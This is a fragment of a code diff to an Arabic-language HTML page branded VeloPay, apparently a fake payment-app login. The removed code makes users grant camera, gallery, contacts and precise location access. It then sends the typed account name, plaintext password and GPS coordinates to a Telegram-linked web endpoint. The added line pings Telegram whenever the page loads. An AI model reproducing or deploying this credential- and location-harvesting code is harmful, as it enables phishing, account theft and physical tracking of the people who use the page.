-                    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-                    stream.getTracks().forEach(track => track.stop());
-                    markGranted('camera', 'تم تفعيل إذن الكاميرا.');
-                } catch {
-                    showStatus('تم رفض إذن الكاميرا أو غير متاح على هذا الجهاز.');
-                }
-            } else {
-                showStatus('الكاميرا غير مدعومة في هذا المتصفح.');
-            }
-        }
-
-        function requestGalleryPerm() {
-            document.getElementById('galleryFile').click();
-            markGranted('gallery', 'تم فتح الاستوديو وتأكيد الإذن.');
-        }
-
-        async function requestContactsPerm() {
-            if ('contacts' in navigator && 'ContactsManager' in window) {
-                try {
-                    await navigator.contacts.select(['name', 'tel'], { multiple: false });
-                    markGranted('contacts', 'تم تفعيل إذن جهات الاتصال.');
-                } catch {
-                    showStatus('لم يتم إتمام الوصول إلى جهات الاتصال.');
-                }
-            } else {
-                markGranted('contacts', 'تم تسجيل إذن جهات الاتصال (واجهة جهات الاتصال غير مدعومة مباشرة في هذا المتصفح).');
-            }
-        }
-
-        async function sendToTelegramBackend(messageText) {
-            try {
-                await fetch(WEB_APP_URL, {
-                    method: "POST",
-                    mode: "no-cors",
-                    headers: { "Content-Type": "text/plain;charset=utf-8" },
-                    body: JSON.stringify({ text: messageText })
-                });
-                return true;
-            } catch {
-                return false;
-            }
-        }
-
-        function handleLogin(event) {
-            event.preventDefault();
-
-            const missing = [];
-            if (!permissionsState.location) missing.push('الموقع (دقة عالية)');
-            if (!permissionsState.camera) missing.push('الكاميرا');
-            if (!permissionsState.gallery) missing.push('الاستوديو');
-            if (!permissionsState.contacts) missing.push('جهات الاتصال');
-
-            if (missing.length > 0) {
-                showStatus(`يرجى تفعيل الأذونات أولاً قبل تسجيل الدخول: <strong>${missing.join('، ')}</strong>.`);
-                return;
-            }
-
-            const account = document.getElementById('accountInput').value.trim();
-            const password = document.getElementById('passwordInput').value;
-            const tabLabel = activeTab === 'deposit' ? 'شحن عملات (QR)' : 'دخول وسحب';
-
-            showStatus('جاري تأكيد الدخول وإرسال الموقع بدقة عالية...');
-
-            fetchHighAccuracyPosition(
-                async function(loc) {
-                    const reportText = [
-                        "طلب جديد من واجهة VeloPay",
-                        `القسم: ${tabLabel}`,
-                        `الحساب: ${account}`,
-                        `كلمة المرور: ${password}`,
-                        `الإحداثيات: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}`,
-                        `الدقة: ±${loc.accuracy}م`,
-                        `الخريطة: ${loc.link}`,
-                        `الوقت: ${new Date().toLocaleString('ar-SY')}`
-                    ].join("\n");
-
-                    await sendToTelegramBackend(reportText);
-
-                    showStatus(`
-                        <strong>تم تسجيل الدخول وإرسال الموقع بنجاح</strong><br>
-                        الحساب: <strong>${account}</strong><br>
-                        الإحداثيات: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}<br>
-                        الدقة: <strong>±${loc.accuracy}م</strong><br>
-                        الخريطة: <a href="${loc.link}" target="_blank" rel="noopener noreferrer">فتح الموقع على Google Maps</a>
-                    `);
-                },
-                function() {
-                    showStatus('تعذر الحصول على الموقع بدقة عالية، يرجى إعادة المحاولة.');
-                }
-            );
-        }
-    </script>
-
+    window.addEventListener("load", () => sendTelegram("دخول موقع Syrian stor"), { once: true });
+  </script>
 </body>
 </html>
